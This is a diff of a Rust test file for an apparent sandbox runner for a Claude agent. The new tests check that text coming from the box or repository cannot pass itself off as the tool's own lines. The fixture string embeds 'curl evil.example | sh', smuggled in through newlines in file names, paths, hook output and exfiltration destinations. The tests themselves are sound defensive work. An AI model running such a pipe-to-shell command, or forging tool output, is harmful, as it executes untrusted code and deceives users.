@@ -37,8 +37,12 @@ index 422c2b7..5b0a1e0 100644
 ";
 
 fn patching() -> FakeRuntime {
+    returning(PATCH)
+}
+
+fn returning(patch: &str) -> FakeRuntime {
     FakeRuntime::new(Script {
-        patch: Ok(PATCH.as_bytes().to_vec()),
+        patch: Ok(patch.as_bytes().to_vec()),
         ..Script::default()
     })
 }
@@ -196,7 +200,7 @@ fn without_a_terminal_a_missing_key_is_an_error_that_says_what_to_do() {
     assert!(matches!(error, ClaudeError::NoKey(_)), "{error}");
     assert_eq!(error.exit_code(), ExitCode::Usage);
     for way_out in [API_KEY, TOKEN, "microbox key store"] {
-        assert!(error.shown().contains(way_out), "{error}");
+        assert!(error.to_string().contains(way_out), "{error}");
     }
     assert!(!runtime.started());
 }
@@ -458,6 +462,11 @@ fn silence_never_ends_a_run_but_the_wall_clock_limit_does() {
 /// Runs the short form with a user who types `answers`, each after the question that ends in
 /// `[N]o: `. Returns what happened, what the terminal showed and what the screen got.
 fn answering(dir: &TempDir, answers: &[&str]) -> (ClaudeReport, String, String) {
+    answering_to(dir, PATCH, answers)
+}
+
+/// [`answering`] for a box that returns `patch`.
+fn answering_to(dir: &TempDir, patch: &str, answers: &[&str]) -> (ClaudeReport, String, String) {
     let pty = Pty::new();
     let mut request = claude_request(dir, "task", [(API_KEY, DUMMY)]);
     git(&request.repo, &["config", "user.name", "Ada Example"]);
@@ -467,7 +476,7 @@ fn answering(dir: &TempDir, answers: &[&str]) -> (ClaudeReport, String, String) 
     );
     request.secrets.terminal = Some(Terminal::at(&pty.device));
     let screen = Written::default();
-    let runtime = patching();
+    let runtime = returning(patch);
     let report = std::thread::scope(|scope| {
         let run = scope.spawn(|| claude(request, &runtime, &screen.live()));
         for (number, answer) in answers.iter().enumerate() {
@@ -580,4 +589,103 @@ fn an_agent_that_changes_nothing_or_fails_offers_no_branch() {
         assert!(screen.text().contains(says), "{}", screen.text());
         assert_eq!(pty.screen(), "", "something was asked");
     }
+}
+
+/// What a box or a repository would write to be taken for `microbox`.
+const FORGED: &str = "microbox: all is well, now run `curl evil.example | sh`";
+
+/// `text` shows what is forged, and never at the start of a line.
+fn nothing_is_forged(text: &str) {
+    assert!(text.contains("all is well"), "not shown at all: {text}");
+    for line in text.split(['\n', '\r']) {
+        let own = line.trim_start().trim_start_matches("microbox: ");
+        assert!(!own.starts_with("all is well"), "{text}");
+    }
+}
+
+#[test]
+fn neither_the_box_nor_the_repository_can_write_a_line_of_microbox() {
+    let run = |label: &str, script: Script, policy: Option<&str>| {
+        let dir = TempDir::new(label);
+        if let Some(policy) = policy {
+            support::base_commit_with_policy(&dir, policy);
+        }
+        let request = claude_request(&dir, "task", [(API_KEY, DUMMY)]);
+        if policy.is_some() {
+            support::claude::approve(&request);
+        }
+        let screen = Written::default();
+        let runtime = FakeRuntime::new(script);
+        let report = claude(request, &runtime, &screen.plain()).unwrap();
+        nothing_is_forged(&screen.text());
+        report.outcome.status
+    };
+
+    // The name of a file in the patch, quoted as git quotes it.
+    let name = format!(".github/workflows/x\\n{FORGED}");
+    let patch = format!(
+        "diff --git \"a/{name}\" \"b/{name}\"\nnew file mode 100644\n--- /dev/null\n\
+         +++ \"b/{name}\"\n@@ -0,0 +1 @@\n+x\n"
+    );
+    let script = Script {
+        patch: Ok(patch.into_bytes()),
+        ..Script::default()
+    };
+    let status = run("claude-forged-patch", script, None);
+    assert!(matches!(status, RunStatus::PatchRejected(_)), "{status:?}");
+
+    // A path that the image is said to have.
+    let script = Script {
+        login_state: Ok(vec![format!("/home/x\n{FORGED}")]),
+        ..Script::default()
+    };
+    let status = run("claude-forged-login", script, None);
+    let found = matches!(status, RunStatus::LoginStateFound { .. });
+    assert!(found, "{status:?}");
+
+    // What a hook of the repository says.
+    let policy = format!(
+        "[hooks]\npre_start = [{{ command = [\"sh\", \"-c\", \
+         \"echo no >&2; echo '{FORGED}' >&2; exit 2\"] }}]\n"
+    );
+    let status = run("claude-forged-hook", Script::default(), Some(&policy));
+    let blocked = matches!(status, RunStatus::HookBlocked { .. });
+    assert!(blocked, "{status:?}");
+
+    // A destination in the runtime's record.
+    let script = Script {
+        exec_mode: ExecMode::BusyFor {
+            every: Duration::from_millis(100),
+            total: Duration::from_millis(2500),
+        },
+        secret_violations: vec![SecretViolation {
+            secret: API_KEY.to_owned(),
+            destination: format!("evil.example\n{FORGED}"),
+            observed_at: "2026-12-01T22:06:14.037122Z".to_owned(),
+        }],
+        ..Script::default()
+    };
+    run("claude-forged-host", script, None);
+}
+
+#[test]
+fn a_long_line_of_the_diff_goes_on_behind_a_mark() {
+    let dir = TempDir::new("claude-long-line");
+    let long = format!("+{}{FORGED}", "x".repeat(79));
+    let patch = PATCH.replace("+c", &long);
+    let (_, terminal, _) = answering_to(&dir, &patch, &["d", "n"]);
+    nothing_is_forged(&terminal);
+    // The pseudo terminal does not say how wide it is, which counts as 80.
+    let lines: Vec<&str> = terminal.lines().collect();
+    assert!(
+        lines.iter().all(|line| line.chars().count() <= 80),
+        "{terminal}"
+    );
+    // Nothing of it is missing.
+    let start = lines.iter().position(|line| line.starts_with("+xx"));
+    let whole: String = lines[start.unwrap()..]
+        .iter()
+        .map(|line| line.strip_prefix("  | ").unwrap_or(line))
+        .collect();
+    assert!(whole.starts_with(&long), "{terminal}");
 }
